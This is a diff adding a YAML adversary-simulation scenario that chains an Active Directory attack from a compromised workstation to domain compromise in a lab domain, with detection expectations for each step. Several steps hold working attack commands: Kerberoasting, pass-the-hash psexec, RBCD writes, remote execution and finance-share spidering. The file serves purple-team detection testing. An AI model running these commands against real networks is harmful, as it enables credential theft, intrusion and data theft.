@@ -1,0 +1,231 @@
+# NEXUS scenario definition — "Assumed Breach: Foothold to Domain Admin"
+#
+# Starts from a low-privileged, already-compromised workstation user
+# (never Domain Admin) and chains through discovery, credential access,
+# lateral movement, and persistence/collection — mirroring the GOAD-style
+# vulnerable-AD paths this lab's Ansible roles provision.
+#
+# Every step declares a telemetry_expectation: the purple-team "contract"
+# that nexus.detect checks against real or fixture-recorded telemetry.
+
+scenario_id: assumed_breach
+name: "Assumed Breach: Foothold to Domain Admin"
+description: >
+  A full adversary-simulation campaign chaining discovery, credential access
+  (Kerberoasting, AS-REP Roasting), lateral movement (PtH/PtT, SMB, WinRM,
+  WMI, RDP, DCOM), a DCSync privilege assessment, RBCD abuse, and
+  persistence/collection/exfiltration — executed against the NEXUS vulnerable
+  AD lab (or replayed from fixtures in --dry-run).
+assumed_breach_host: ws01.corp.nexuslab.local
+tags: ["active-directory", "assumed-breach", "lateral-movement", "credential-access"]
+
+steps:
+  - step_id: discover-domain-accounts
+    name: "Enumerate domain accounts and groups"
+    technique_id: T1087.002
+    tactic: discovery
+    executor: caldera
+    target_host: ws01.corp.nexuslab.local
+    ability_ref: "caldera-ability-account-discovery-domain"
+    description: Enumerate domain users and privileged groups from the foothold workstation.
+    telemetry_expectation:
+      event_sources: ["security:4661", "sysmon:1"]
+      sigma_rule_ids: ["win_ad_user_enum_net_commands"]
+      notes: "Expect net.exe / Get-ADUser invocation to be logged via Sysmon process creation."
+
+  - step_id: discover-network
+    name: "Enumerate reachable hosts and services"
+    technique_id: T1018
+    tactic: discovery
+    executor: netexec
+    target_host: ws01.corp.nexuslab.local
+    command: "nxc smb {{subnet}} -u {{user}} -p {{password}}"
+    depends_on: [discover-domain-accounts]
+    telemetry_expectation:
+      event_sources: ["zeek:conn", "suricata:alert"]
+      sigma_rule_ids: ["net_smb_enum_sweep"]
+
+  - step_id: discover-trusts
+    name: "Enumerate domain trust relationships"
+    technique_id: T1482
+    tactic: discovery
+    executor: caldera
+    target_host: ws01.corp.nexuslab.local
+    ability_ref: "caldera-ability-domain-trust-discovery"
+    depends_on: [discover-domain-accounts]
+    telemetry_expectation:
+      event_sources: ["security:4662"]
+      sigma_rule_ids: ["win_ad_trust_enum"]
+
+  - step_id: kerberoast
+    name: "Kerberoast service-account SPNs"
+    technique_id: T1558.003
+    tactic: credential-access
+    executor: impacket
+    target_host: ws01.corp.nexuslab.local
+    command: "GetUserSPNs.py corp.nexuslab.local/{{user}}:{{password}} -dc-ip {{dc_ip}} -request"
+    depends_on: [discover-domain-accounts]
+    telemetry_expectation:
+      event_sources: ["security:4769"]
+      sigma_rule_ids: ["win_kerberoasting_rc4_tgs"]
+      expected_log_fields: {ticket_encryption_type: "0x17"}
+      notes: "RC4 TGS requests for service accounts are the classic Kerberoasting signal."
+
+  - step_id: asrep-roast
+    name: "AS-REP roast accounts without pre-auth"
+    technique_id: T1558.004
+    tactic: credential-access
+    executor: impacket
+    target_host: ws01.corp.nexuslab.local
+    command: "GetNPUsers.py corp.nexuslab.local/ -usersfile users.txt -no-pass -dc-ip {{dc_ip}}"
+    depends_on: [discover-domain-accounts]
+    telemetry_expectation:
+      event_sources: ["security:4768"]
+      sigma_rule_ids: ["win_asrep_roasting_no_preauth"]
+
+  - step_id: dcsync-assessment
+    name: "Assess DCSync (Replicating Directory Changes) permissions"
+    technique_id: T1003.006
+    tactic: credential-access
+    executor: caldera
+    target_host: dc01.corp.nexuslab.local
+    ability_ref: "caldera-ability-dcsync-assessment"
+    depends_on: [kerberoast]
+    description: Assessment-only by default; does not exfiltrate the NTDS.dit hashes unless --live --allow-dcsync is set.
+    telemetry_expectation:
+      event_sources: ["security:4662"]
+      sigma_rule_ids: ["win_dcsync_replication_request"]
+      notes: "Directory Replication Service (DRS) GetNCChanges from a non-DC source is the signal."
+
+  - step_id: pth-lateral
+    name: "Pass-the-Hash to a second workstation"
+    technique_id: T1550.002
+    tactic: lateral-movement
+    executor: impacket
+    target_host: ws02.corp.nexuslab.local
+    command: "psexec.py -hashes {{ntlm_hash}} corp.nexuslab.local/{{svc_account}}@ws02.corp.nexuslab.local"
+    depends_on: [kerberoast]
+    telemetry_expectation:
+      event_sources: ["security:4624", "sysmon:1", "sysmon:3"]
+      sigma_rule_ids: ["win_pth_logon_type3_admin"]
+
+  - step_id: ptt-lateral
+    name: "Pass-the-Ticket using the Kerberoasted TGT"
+    technique_id: T1550.003
+    tactic: lateral-movement
+    executor: impacket
+    target_host: fs01.corp.nexuslab.local
+    command: "wmiexec.py -k -no-pass corp.nexuslab.local/{{svc_account}}@fs01.corp.nexuslab.local"
+    depends_on: [pth-lateral]
+    telemetry_expectation:
+      event_sources: ["security:4769", "security:4624"]
+      sigma_rule_ids: ["win_ptt_anomalous_tgs"]
+
+  - step_id: lateral-smb
+    name: "Lateral movement via SMB admin shares"
+    technique_id: T1021.002
+    tactic: lateral-movement
+    executor: netexec
+    target_host: fs01.corp.nexuslab.local
+    command: "nxc smb fs01.corp.nexuslab.local -u {{svc_account}} -H {{ntlm_hash}} -x whoami"
+    depends_on: [ptt-lateral]
+    telemetry_expectation:
+      event_sources: ["security:5140", "sysmon:3"]
+      sigma_rule_ids: ["win_smb_admin_share_access"]
+
+  - step_id: lateral-winrm
+    name: "Lateral movement via WinRM"
+    technique_id: T1021.006
+    tactic: lateral-movement
+    executor: netexec
+    target_host: ws02.corp.nexuslab.local
+    command: "nxc winrm ws02.corp.nexuslab.local -u {{svc_account}} -H {{ntlm_hash}}"
+    depends_on: [pth-lateral]
+    telemetry_expectation:
+      event_sources: ["security:4624", "sysmon:1"]
+      sigma_rule_ids: ["win_winrm_remote_powershell"]
+
+  - step_id: lateral-wmi
+    name: "Lateral movement / execution via WMI"
+    technique_id: T1047
+    tactic: execution
+    executor: impacket
+    target_host: ws02.corp.nexuslab.local
+    command: "wmiexec.py {{svc_account}}:{{password}}@ws02.corp.nexuslab.local"
+    depends_on: [pth-lateral]
+    telemetry_expectation:
+      event_sources: ["sysmon:1", "security:4688"]
+      sigma_rule_ids: ["win_wmi_remote_process_create"]
+
+  - step_id: lateral-rdp
+    name: "Lateral movement via RDP"
+    technique_id: T1021.001
+    tactic: lateral-movement
+    executor: caldera
+    target_host: ws02.corp.nexuslab.local
+    ability_ref: "caldera-ability-rdp-lateral"
+    depends_on: [pth-lateral]
+    telemetry_expectation:
+      event_sources: ["security:4624", "security:4778"]
+      sigma_rule_ids: ["win_rdp_logon_type10"]
+
+  - step_id: lateral-dcom
+    name: "Lateral movement via DCOM (MMC20.Application)"
+    technique_id: T1021.003
+    tactic: lateral-movement
+    executor: impacket
+    target_host: ws02.corp.nexuslab.local
+    command: "dcomexec.py {{svc_account}}:{{password}}@ws02.corp.nexuslab.local"
+    depends_on: [pth-lateral]
+    telemetry_expectation:
+      event_sources: ["sysmon:1", "sysmon:17"]
+      sigma_rule_ids: ["win_dcom_mmc_lateral_movement"]
+
+  - step_id: rbcd-abuse
+    name: "Abuse Resource-Based Constrained Delegation"
+    technique_id: T1098
+    tactic: persistence
+    executor: impacket
+    target_host: ws02.corp.nexuslab.local
+    command: "rbcd.py -delegate-to fs01$ -delegate-from attacker-computer$ -action write corp.nexuslab.local/{{svc_account}}:{{password}}"
+    depends_on: [lateral-wmi]
+    telemetry_expectation:
+      event_sources: ["security:5136", "security:4742"]
+      sigma_rule_ids: ["win_rbcd_msds_allowedtoactonbehalf_write"]
+      notes: "Write to msDS-AllowedToActOnBehalfOfOtherIdentity on a computer object."
+
+  - step_id: persistence-scheduled-task
+    name: "Establish persistence via scheduled task"
+    technique_id: T1053.005
+    tactic: persistence
+    executor: netexec
+    target_host: fs01.corp.nexuslab.local
+    command: "nxc smb fs01.corp.nexuslab.local -u {{svc_account}} -H {{ntlm_hash}} -x 'schtasks /create ...'"
+    depends_on: [lateral-smb]
+    telemetry_expectation:
+      event_sources: ["security:4698", "sysmon:1"]
+      sigma_rule_ids: ["win_scheduled_task_created_remote"]
+
+  - step_id: collection
+    name: "Collect sensitive files from the file server"
+    technique_id: T1005
+    tactic: collection
+    executor: netexec
+    target_host: fs01.corp.nexuslab.local
+    command: "nxc smb fs01.corp.nexuslab.local -u {{svc_account}} -H {{ntlm_hash}} --spider Finance$ -p '*.xlsx,*.docx'"
+    depends_on: [lateral-smb]
+    telemetry_expectation:
+      event_sources: ["security:5145", "sysmon:11"]
+      sigma_rule_ids: ["win_mass_file_access_fileshare"]
+
+  - step_id: exfiltration
+    name: "Simulate exfiltration over the C2 channel"
+    technique_id: T1041
+    tactic: exfiltration
+    executor: caldera
+    target_host: fs01.corp.nexuslab.local
+    ability_ref: "caldera-ability-c2-exfil-simulated"
+    depends_on: [collection]
+    telemetry_expectation:
+      event_sources: ["zeek:conn", "suricata:alert"]
+      sigma_rule_ids: ["net_c2_beacon_exfil_pattern"]
